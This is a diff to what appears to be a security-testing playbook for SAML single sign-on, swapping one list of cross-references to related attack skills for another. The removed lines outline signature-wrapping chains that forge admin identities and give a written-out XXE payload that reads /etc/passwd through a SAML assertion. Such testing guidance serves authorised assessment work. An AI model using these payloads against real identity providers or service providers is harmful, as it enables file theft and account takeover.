-- **`hunt-oauth`** — SAML-fronted OAuth issuers turn assertion-level bugs into token-level ATO. Chain primitive: SP issues OAuth bearer tokens after SAML assertion validation + XSW alters NameID to admin → SP's token endpoint issues OAuth token bearing admin claims → all downstream OAuth-scoped APIs (admin API, billing API, user-management API) grant admin access from a single forged assertion.
-- **`hunt-xxe`** — SAML assertions ARE XML; XXE in the assertion parser is a separate chain on top of XSW. Chain primitive: SAML parser without `disallow-doctype-decl` + `<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>` in assertion + `<NameID>&xxe;</NameID>` → SP renders/logs NameID → /etc/passwd contents leak in error response or audit log → file-read primitive on SAML SP infrastructure.
-- **`security-arsenal`** — Pull the SAML/XSW Payload Catalog (XSW1-XSW8 templates, comment-injection variants for libxml/Xerces/MSXML parser differences, signature-wrapping with multiple Reference elements, key-confusion payloads where attacker-IdP-signed assertions are accepted by trust-naive SPs) and the always-rejected list for "SAMLResponse accepted on the wrong endpoint" claims that don't actually validate.
-- **`triage-validation`** — Run the Pre-Severity Gate before claiming Critical on a SAML "vulnerability" that only modifies non-security-relevant attributes (display name, locale) without altering NameID, AuthnContext, or role-bearing AttributeStatements. Theoretical XML manipulation that doesn't cross an authorization boundary is Informational, not Critical — the auth-decision-changing step is the gate.
+- **`hunt-ato`** — SAML bypass is the direct account-takeover chain: forged NameID → victim session; admin-role AttributeStatement → privilege escalation.
+- **`hunt-auth-bypass`** — the client-trusted-auth-gate family (SSO/SAML token trust) overlaps; cross-check any assertion-gated endpoint.
+- **`hunt-xxe`** — SAMLRequest/SAMLResponse are attacker-controlled XML; XXE and OOB file reads apply to pre-validation parsing.
+- **`hunt-ssti` / `hunt-markup-injection`** — XSLT/transform abuse and canonicalization tricks share technique space.
+- **`hunt-session`** — the forged session (from a SAML assertion) persists and is the target of session-invalidation checks.
+- **`security-arsenal`** — SAML Raider XSW sweep, base64/DEFLATE decode, xmlsec1 usage.
+- **`wstg`** — WSTG-ATHN-05 (SAML-based SSO authentication) is the governing test; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
